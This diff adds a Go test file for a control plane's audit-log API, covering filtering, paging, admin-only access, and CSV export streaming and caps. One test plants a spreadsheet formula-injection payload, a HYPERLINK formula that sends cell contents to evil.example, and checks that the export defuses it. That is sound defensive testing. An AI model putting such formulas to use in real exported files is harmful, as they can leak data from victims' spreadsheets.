@@ -1,0 +1,369 @@
+package httpapi
+
+import (
+	"bytes"
+	"context"
+	"encoding/csv"
+	"errors"
+	"fmt"
+	"io"
+	"iter"
+	"log/slog"
+	"net"
+	"net/http"
+	"net/http/httptest"
+	"net/url"
+	"slices"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/ohmyrasp/control-plane/internal/control"
+)
+
+// record writes n entries of one action by actor, each under its own resource.
+func recordAudit(t *testing.T, store control.Store, actorID string, action string, resources ...string) {
+	t.Helper()
+	for _, resource := range resources {
+		if err := store.RecordAuditLog(t.Context(), actorID, action, resource, map[string]any{"note": "kept " + resource}); err != nil {
+			t.Fatal(err)
+		}
+	}
+}
+
+// The list answers newest first in pages a cursor continues, with each actor
+// as it was recorded, and takes each filter the contract declares.
+func TestAuditLogsListWithFiltersPagesAndActors(t *testing.T) {
+	now := time.Date(2026, 5, 31, 0, 0, 0, 0, time.UTC)
+	store := testMemoryStore(func() time.Time { return now })
+	client := newTestClientWithServer(t, NewServer(store, slog.New(slog.NewTextHandler(io.Discard, nil))))
+	token := client.login(t)
+	ada, _ := client.createUser(t, "ada@example.test", []control.Role{control.RoleViewer}, []string{"app_default"})
+	// Entry pol_N is recorded at minute N.
+	record := func(minute int, actorID string, action string) {
+		now = time.Date(2026, 5, 31, 0, minute, 0, 0, time.UTC)
+		recordAudit(t, store, actorID, action, fmt.Sprintf("pol_%d", minute))
+	}
+	record(1, ada.ID, "policy.assign")
+	record(2, ada.ID, "policy.assign")
+	record(3, ada.ID, "policy.assign")
+	record(4, testAdminID, "policy.assign")
+	record(5, testAdminID, "user.update")
+
+	page := client.request(t, http.MethodGet, "/api/v1/audit-logs?action=policy.assign&limit=3", token, nil)
+	items := arrayValue(t, page, "items")
+	resources := func(items []any) []string {
+		var out []string
+		for _, item := range items {
+			out = append(out, item.(map[string]any)["resource"].(string))
+		}
+		return out
+	}
+	if got := resources(items); !slices.Equal(got, []string{"pol_4", "pol_3", "pol_2"}) {
+		t.Fatalf("expected the newest three entries of the action, got %v", got)
+	}
+	cursor := stringValue(t, page, "next_cursor")
+	next := client.request(t, http.MethodGet, "/api/v1/audit-logs?action=policy.assign&limit=3&cursor="+url.QueryEscape(cursor), token, nil)
+	if got := resources(arrayValue(t, next, "items")); !slices.Equal(got, []string{"pol_1"}) {
+		t.Fatalf("expected the oldest entry on the second page, got %v", got)
+	}
+	if _, more := next["next_cursor"]; more {
+		t.Fatalf("expected the last page to name no cursor, got %v", next["next_cursor"])
+	}
+
+	entry := items[1].(map[string]any)
+	want := map[string]any{"kind": "user", "id": ada.ID, "name": "ada@example.test", "email": "ada@example.test"}
+	if actor := objectValue(t, entry, "actor"); fmt.Sprint(actor) != fmt.Sprint(want) {
+		t.Fatalf("expected the actor as recorded, got %v want %v", actor, want)
+	}
+	if details := objectValue(t, entry, "details"); details["note"] != "kept pol_3" {
+		t.Fatalf("expected the details, got %v", details)
+	}
+
+	for query, want := range map[string][]string{
+		"actor_id=" + ada.ID + "&action=policy.assign":                           {"pol_3", "pol_2", "pol_1"},
+		"actor_id=" + ada.ID + "&resource=pol_2":                                 {"pol_2"},
+		"resource=pol_":                                                          {"pol_5", "pol_4", "pol_3", "pol_2", "pol_1"},
+		"action=user.update":                                                     {"pol_5"},
+		"action=policy":                                                          nil,
+		"action=policy.assign&to=2026-05-31T00:01:00Z":                           nil,
+		"action=policy.assign&from=2099-01-01T00:00:00Z":                         nil,
+		"action=policy.assign&from=2026-05-31T00:03:00Z":                         {"pol_4", "pol_3"},
+		"action=policy.assign&to=2026-05-31T00:03:00Z":                           {"pol_2", "pol_1"},
+		"action=policy.assign&from=2026-05-31T00:02:00Z&to=2026-05-31T00:04:00Z": {"pol_3", "pol_2"},
+	} {
+		got := resources(arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?"+query, token, nil), "items"))
+		if !slices.Equal(got, want) && !(len(got) == 0 && len(want) == 0) {
+			t.Errorf("?%s: got %v want %v", query, got, want)
+		}
+	}
+}
+
+func TestAuditLogsRefuseWhatTheContractDoesNotAllow(t *testing.T) {
+	client := newTestClient(t)
+	token := client.login(t)
+	recordAudit(t, client.store, testAdminID, "cursor.test", "one", "two")
+	other := client.request(t, http.MethodGet, "/api/v1/audit-logs?limit=1", token, nil)
+	cursor := stringValue(t, other, "next_cursor")
+	for name, tc := range map[string]struct {
+		query string
+		field string
+		code  string
+	}{
+		"to before from":         {"from=2026-05-31T12:00:00Z&to=2026-05-31T11:00:00Z", "/to", "out_of_range"},
+		"a time that is no time": {"from=yesterday", "/from", "invalid_format"},
+		"a limit of zero":        {"limit=0", "/limit", "out_of_range"},
+		"a limit over the cap":   {"limit=201", "/limit", "out_of_range"},
+		"a long action":          {"action=" + strings.Repeat("a", 101), "/action", "too_long"},
+		"a long resource":        {"resource=" + strings.Repeat("a", 201), "/resource", "too_long"},
+		"a made-up cursor":       {"cursor=bogus", "/cursor", "invalid_format"},
+		"another list's cursor":  {"action=x&cursor=" + url.QueryEscape(cursor), "/cursor", "not_allowed"},
+	} {
+		rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs?"+tc.query, token, nil, nil)
+		if rec.Code != http.StatusBadRequest || !strings.Contains(rec.Body.String(), `"path":"`+tc.field+`"`) || !strings.Contains(rec.Body.String(), `"code":"`+tc.code+`"`) {
+			t.Errorf("%s: expected 400 with %s %s, got %d %s", name, tc.field, tc.code, rec.Code, rec.Body.String())
+		}
+	}
+}
+
+// Audit entries are the administrators'; every other role is refused the list,
+// an entry and the export, and a signed-out caller is asked to sign in.
+func TestAuditLogsAreForAdministratorsOnly(t *testing.T) {
+	client := newTestClient(t)
+	admin := client.login(t)
+	entry := arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?limit=1", admin, nil), "items")[0].(map[string]any)["id"].(string)
+	_, viewer := client.createUser(t, "viewer@example.test", []control.Role{control.RoleViewer}, nil)
+	_, engineer := client.createUser(t, "engineer@example.test", []control.Role{control.RoleSecurityEngineer}, []string{"app_default"})
+	for _, path := range []string{"/api/v1/audit-logs", "/api/v1/audit-logs/" + entry, "/api/v1/audit-logs/export"} {
+		for name, token := range map[string]string{"viewer": viewer, "security engineer": engineer} {
+			assertErrorBody(t, client.raw(t, http.MethodGet, path, token, nil, nil), http.StatusForbidden, map[string]any{"error": "forbidden", "message": "You do not have permission to do this."})
+			_ = name
+		}
+		assertErrorBody(t, client.raw(t, http.MethodGet, path, "", nil, nil), http.StatusUnauthorized, map[string]any{"error": "unauthorized", "message": "Authentication is required."})
+	}
+}
+
+// An entry opens by its id wherever it is in the list, as the list shows it,
+// and an id that is no entry is 404. The export's path is not an entry id.
+func TestAuditLogEntryOpensById(t *testing.T) {
+	client := newTestClient(t)
+	token := client.login(t)
+	recordAudit(t, client.store, testAdminID, "policy.assign", "pol_old")
+	for i := range 3 {
+		recordAudit(t, client.store, testAdminID, "user.update", fmt.Sprintf("usr_%d", i))
+	}
+	all := arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?resource=pol_old", token, nil), "items")
+	listed := all[0].(map[string]any)
+	got := client.request(t, http.MethodGet, "/api/v1/audit-logs/"+listed["id"].(string), token, nil)
+	if fmt.Sprint(got) != fmt.Sprint(listed) {
+		t.Fatalf("expected the entry as the list shows it\n got: %v\nlist: %v", got, listed)
+	}
+	assertErrorBody(t, client.raw(t, http.MethodGet, "/api/v1/audit-logs/aud_missing", token, nil, nil), http.StatusNotFound,
+		map[string]any{"error": "not_found", "message": "The requested resource does not exist."})
+	if rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export", token, nil, nil); rec.Code != http.StatusOK || !strings.HasPrefix(rec.Header().Get("Content-Type"), "text/csv") {
+		t.Fatalf("expected the export, got %d %s", rec.Code, rec.Header().Get("Content-Type"))
+	}
+}
+
+func readCSV(t *testing.T, rec *httptest.ResponseRecorder) [][]string {
+	t.Helper()
+	if rec.Code != http.StatusOK {
+		t.Fatalf("export: %d %s", rec.Code, rec.Body.String())
+	}
+	rows, err := csv.NewReader(bytes.NewReader(rec.Body.Bytes())).ReadAll()
+	if err != nil {
+		t.Fatalf("the export is not CSV: %v", err)
+	}
+	return rows
+}
+
+// A spreadsheet runs a cell that starts with =, +, - or @ as a formula, and
+// the log holds text anyone can influence: names, resources, details.
+func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
+	client := newTestClient(t)
+	token := client.login(t)
+	attacker, err := client.store.CreateUser(t.Context(), testAdminID, control.User{
+		Email: "attacker@example.test", Name: `=HYPERLINK("http://evil.example/?"&A1,"x")`, Roles: []control.Role{control.RoleViewer},
+	}, testUserPassword)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, resource := range []string{"=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", "plain", "a=b"} {
+		recordAudit(t, client.store, attacker.ID, "formula.test", resource)
+	}
+	rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?actor_id="+attacker.ID, token, nil, nil)
+	rows := readCSV(t, rec)
+	if got, want := rows[0], []string{"id", "created_at", "actor_kind", "actor_id", "actor_name", "actor_email", "action", "resource", "details"}; !slices.Equal(got, want) {
+		t.Fatalf("expected the header %v, got %v", want, got)
+	}
+	var resources []string
+	for _, row := range rows[1:] {
+		resources = append(resources, row[7])
+		if row[4] != `'`+`=HYPERLINK("http://evil.example/?"&A1,"x")` {
+			t.Fatalf("expected the actor's name to be text, got %q", row[4])
+		}
+		if row[2] != "user" || row[3] != attacker.ID || row[5] != "attacker@example.test" || row[6] != "formula.test" {
+			t.Fatalf("unexpected row %q", row)
+		}
+	}
+	slices.Sort(resources)
+	want := []string{"'+1", "'-1", "'=1+1", "'@SUM(A1)", "'\t=1", "'\r=1", "a=b", "plain"}
+	slices.Sort(want)
+	if !slices.Equal(resources, want) {
+		t.Fatalf("expected every formula-looking resource made text, got %q want %q", resources, want)
+	}
+	if got := rec.Header().Get("X-Truncated"); got != "false" {
+		t.Fatalf("expected X-Truncated false, got %q", got)
+	}
+	if got := rec.Header().Get("Content-Disposition"); !strings.HasPrefix(got, "attachment;") {
+		t.Fatalf("expected a download, got %q", got)
+	}
+}
+
+// The export holds the newest 10,000 matching entries and says when it left
+// older ones out, before the first byte of the file.
+func TestAuditExportStopsAtTenThousandAndSaysSo(t *testing.T) {
+	tick := time.Date(2026, 5, 31, 0, 0, 0, 0, time.UTC)
+	store := testMemoryStore(func() time.Time { tick = tick.Add(time.Microsecond); return tick })
+	client := newTestClientWithServer(t, NewServer(store, slog.New(slog.NewTextHandler(io.Discard, nil))))
+	token := client.login(t)
+	for i := range control.AuditExportCap {
+		recordAudit(t, client.store, testAdminID, "bulk.test", fmt.Sprintf("bulk-%05d", i))
+	}
+	exact := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=bulk.test", token, nil, nil)
+	if rows := readCSV(t, exact); len(rows) != control.AuditExportCap+1 || exact.Header().Get("X-Truncated") != "false" {
+		t.Fatalf("expected exactly the cap, whole, got %d rows truncated %q", len(rows)-1, exact.Header().Get("X-Truncated"))
+	}
+	recordAudit(t, client.store, testAdminID, "bulk.test", "bulk-extra")
+	over := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=bulk.test", token, nil, nil)
+	rows := readCSV(t, over)
+	if len(rows) != control.AuditExportCap+1 || over.Header().Get("X-Truncated") != "true" {
+		t.Fatalf("expected the cap and the truncation flag, got %d rows truncated %q", len(rows)-1, over.Header().Get("X-Truncated"))
+	}
+	if rows[1][7] != "bulk-extra" || rows[len(rows)-1][7] != "bulk-00001" {
+		t.Fatalf("expected the newest entries, got %q first and %q last", rows[1][7], rows[len(rows)-1][7])
+	}
+	narrow := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=bulk.test&resource=bulk-extra", token, nil, nil)
+	if rows := readCSV(t, narrow); len(rows) != 2 || narrow.Header().Get("X-Truncated") != "false" {
+		t.Fatalf("expected a narrower export to be whole, got %d rows truncated %q", len(rows)-1, narrow.Header().Get("X-Truncated"))
+	}
+}
+
+// scriptedExport serves entries from a function, so a test decides when each
+// one is produced.
+type scriptedExport struct {
+	entries func(yield func(control.AuditLog, error) bool)
+}
+
+func (e scriptedExport) Truncated() bool { return false }
+func (e scriptedExport) Entries() iter.Seq2[control.AuditLog, error] {
+	return e.entries
+}
+func (e scriptedExport) Close() error { return nil }
+
+type exportingStore struct {
+	control.Store
+	export control.AuditExport
+}
+
+func (s exportingStore) ExportAuditLogs(context.Context, control.AuditFilter, int) (control.AuditExport, error) {
+	return s.export, nil
+}
+
+func scriptedEntry(i int) control.AuditLog {
+	return control.AuditLog{ID: fmt.Sprintf("aud_%05d", i), Action: "stream.test", Resource: fmt.Sprintf("res-%05d", i), CreatedAt: time.Now(),
+		Actor: control.RecordedActor{Kind: control.ActorSystem}, Details: map[string]any{"padding": strings.Repeat("x", 100)}}
+}
+
+func serveScripted(t *testing.T, export control.AuditExport) (*httptest.Server, string) {
+	t.Helper()
+	store := exportingStore{Store: testMemoryStore(time.Now), export: export}
+	server := httptest.NewServer(NewServer(store, slog.New(slog.NewTextHandler(io.Discard, nil))).Routes())
+	t.Cleanup(server.Close)
+	body, _ := io.ReadAll(must(http.Post(server.URL+"/api/v1/auth/login", "application/json", strings.NewReader(`{"email":"admin@ohmyrasp.local","password":"change-me"}`))).Body)
+	_, after, _ := strings.Cut(string(body), `"token":"`)
+	token, _, _ := strings.Cut(after, `"`)
+	return server, token
+}
+
+// Rows reach the client while the store is still producing them, so the
+// server holds no more than a few buffers of the file however long the export.
+// It reads the socket directly: the test is about what the server has sent.
+func TestAuditExportStreamsRowsBeforeTheStoreIsDone(t *testing.T) {
+	release := make(chan struct{})
+	var once sync.Once
+	unblock := func() { once.Do(func() { close(release) }) }
+	server, token := serveScripted(t, scriptedExport{entries: func(yield func(control.AuditLog, error) bool) {
+		for i := range 300 {
+			if !yield(scriptedEntry(i), nil) {
+				return
+			}
+		}
+		<-release
+		for i := 300; i < 310; i++ {
+			if !yield(scriptedEntry(i), nil) {
+				return
+			}
+		}
+	}})
+	t.Cleanup(unblock) // runs before the server closes, which waits for the handler
+	conn, err := net.Dial("tcp", server.Listener.Addr().String())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer conn.Close()
+	fmt.Fprintf(conn, "GET /api/v1/audit-logs/export HTTP/1.1\r\nHost: test\r\nAuthorization: Bearer %s\r\n\r\n", token)
+	var received []byte
+	buffer := make([]byte, 64*1024)
+	for deadline := time.Now().Add(10 * time.Second); len(received) < 20*1024; {
+		conn.SetReadDeadline(deadline)
+		n, err := conn.Read(buffer)
+		received = append(received, buffer[:n]...)
+		if err != nil {
+			t.Fatalf("expected 20 KiB of rows before the store finished, got %d bytes (%v)", len(received), err)
+		}
+	}
+	if !bytes.Contains(received, []byte("X-Truncated: false")) || !bytes.Contains(received, []byte("res-00000")) || bytes.Contains(received, []byte("res-00309")) {
+		t.Fatalf("expected the header and the first rows only, got %d bytes", len(received))
+	}
+	unblock()
+	for deadline := time.Now().Add(10 * time.Second); !bytes.Contains(received, []byte("0\r\n\r\n")); {
+		conn.SetReadDeadline(deadline)
+		n, err := conn.Read(buffer)
+		received = append(received, buffer[:n]...)
+		if err != nil {
+			t.Fatalf("expected the rest of the file after the release (%v)", err)
+		}
+	}
+	if !bytes.Contains(received, []byte("res-00309")) {
+		t.Fatal("expected the last row after the release")
+	}
+}
+
+// When the snapshot fails after the status line is sent, the response ends
+// without the chunked terminator, so the client can tell the file is incomplete.
+func TestAuditExportThatFailsMidwayEndsTheResponseBroken(t *testing.T) {
+	server, token := serveScripted(t, scriptedExport{entries: func(yield func(control.AuditLog, error) bool) {
+		for i := range 400 {
+			if !yield(scriptedEntry(i), nil) {
+				return
+			}
+		}
+		yield(control.AuditLog{}, fmt.Errorf("the snapshot is gone"))
+	}})
+	conn, err := net.Dial("tcp", server.Listener.Addr().String())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer conn.Close()
+	fmt.Fprintf(conn, "GET /api/v1/audit-logs/export HTTP/1.1\r\nHost: test\r\nAuthorization: Bearer %s\r\n\r\n", token)
+	conn.SetReadDeadline(time.Now().Add(10 * time.Second))
+	received, err := io.ReadAll(conn)
+	if err != nil && !errors.Is(err, io.EOF) {
+		t.Fatalf("expected the server to close the connection, got %v", err)
+	}
+	if !bytes.Contains(received, []byte("res-00100")) || bytes.HasSuffix(received, []byte("0\r\n\r\n")) {
+		t.Fatalf("expected the rows sent so far and no terminating chunk, got %d bytes ending %q", len(received), received[max(0, len(received)-20):])
+	}
+}
